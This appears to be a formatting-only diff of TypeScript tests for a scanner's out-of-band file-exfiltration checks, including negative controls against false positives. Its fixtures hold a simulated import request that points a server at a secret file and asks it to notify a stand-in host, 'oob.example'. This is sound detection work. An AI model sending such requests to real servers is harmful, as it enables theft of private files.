@@ -177,7 +177,11 @@ function loopbackSend(factLog: HostFactLog): CodingProveHostOptions['send'] {
       } as never,
       { actorTenant: 't-a', startedAt, wireAuthCustody: vaultCustodyOf(persona) },
     )
-    return { status: res.status, headers: { ...respHeaders, 'x-kovo-exchange-id': exchangeId }, body }
+    return {
+      status: res.status,
+      headers: { ...respHeaders, 'x-kovo-exchange-id': exchangeId },
+      body,
+    }
   }
 }
 
@@ -244,11 +248,18 @@ describe('egress_exfil fs_sentinel_egress: host sentinel echo on the probe callb
 
   for (const [twin, targetMode, code] of [
     ['a root-contained import', 'contained', 'egress_exfil_no_victim_echo'],
-    ['a callback without the attested egress preamble', 'no_preamble', 'egress_exfil_no_victim_echo'],
+    [
+      'a callback without the attested egress preamble',
+      'no_preamble',
+      'egress_exfil_no_victim_echo',
+    ],
     ['a target that also returns the file in-band', 'in_band_too', 'egress_exfil_secret_public'],
   ] as const) {
     it(`${twin} never confirms (0 FP)`, async () => {
-      const { outcome, counters } = await proveSentinelEgress(`a12-sentinel-${targetMode}`, targetMode)
+      const { outcome, counters } = await proveSentinelEgress(
+        `a12-sentinel-${targetMode}`,
+        targetMode,
+      )
       assert.equal(outcome.confirmed, false)
       assert.equal(outcome.reasonCode, code, JSON.stringify(outcome))
       assert.ok(!counters.includes('coding_prove.egress_exfil.fs_sentinel.confirmed'))
@@ -262,12 +273,23 @@ const ORIGIN = 'http://127.0.0.1:9'
 /** One pure kernel round: a silent same-operation control, then the probe whose callback echoes the sentinel. */
 function round(): SentinelEgressInput {
   const [plaintext, probeToken, controlToken] = [hex(), hex(), hex()]
-  const ex = (exchangeId: string, startedAt: number, source: string, token: string): EgressExchange => {
+  const ex = (
+    exchangeId: string,
+    startedAt: number,
+    source: string,
+    token: string,
+  ): EgressExchange => {
     const body = JSON.stringify({ source, notify: `https://oob.example/${token}` })
     const requestHeaders = { 'content-type': 'application/json' }
     return {
       ...{ exchangeId, actorId: 'alice', startedAt, endedAt: startedAt + 5 },
-      request: { origin: ORIGIN, method: 'POST', pathAndQuery: '/api/import', requestHeaders, requestBody: body },
+      request: {
+        origin: ORIGIN,
+        method: 'POST',
+        pathAndQuery: '/api/import',
+        requestHeaders,
+        requestBody: body,
+      },
       wire: `POST /api/import HTTP/1.1\r\ncontent-type: application/json\r\n\r\n${body}`,
       reply: 'HTTP/1.1 200\r\ncontent-type: application/json\r\n\r\n{"ok":true}',
     }
@@ -278,7 +300,10 @@ function round(): SentinelEgressInput {
   })
   return {
     ...{ runId: 'r1', actorId: 'alice', sentinel: { plaintext, plantedAtMs: 100 } },
-    transcript: [ex('c', 200, 'notes.txt', controlToken), ex('p', 300, '/srv/kovo-fs-a/secret-b', probeToken)],
+    transcript: [
+      ex('c', 200, 'notes.txt', controlToken),
+      ex('p', 300, '/srv/kovo-fs-a/secret-b', probeToken),
+    ],
     probe: { exchangeId: 'p', token: probeToken },
     control: { exchangeId: 'c', token: controlToken },
     hits: [hit(controlToken, 203, false), hit(probeToken, 303, true)],
@@ -292,7 +317,11 @@ describe('assessSentinelEgress: pure negative controls over the shared causal co
     assert.equal(v.confirmed, true, JSON.stringify(v))
   })
 
-  const cases: readonly (readonly [string, (r: SentinelEgressInput) => SentinelEgressInput, string])[] = [
+  const cases: readonly (readonly [
+    string,
+    (r: SentinelEgressInput) => SentinelEgressInput,
+    string,
+  ])[] = [
     [
       'a cut echo scan on the control callback',
       r => ({ ...r, hits: [{ ...r.hits[0]!, echoScan: 'cut' }, r.hits[1]!] }),
@@ -325,7 +354,12 @@ describe('assessSentinelEgress: pure negative controls over the shared causal co
         const body = JSON.stringify({ note: r.sentinel.plaintext })
         const seed: EgressExchange = {
           ...{ exchangeId: 's', actorId: 'bob', startedAt: 150, endedAt: 151 },
-          request: { origin: ORIGIN, method: 'POST', pathAndQuery: '/api/notes', requestBody: body },
+          request: {
+            origin: ORIGIN,
+            method: 'POST',
+            pathAndQuery: '/api/notes',
+            requestBody: body,
+          },
           wire: `POST /api/notes HTTP/1.1\r\ncontent-type: application/json\r\n\r\n${body}`,
           reply: 'HTTP/1.1 200\r\n\r\n{"ok":true}',
         }
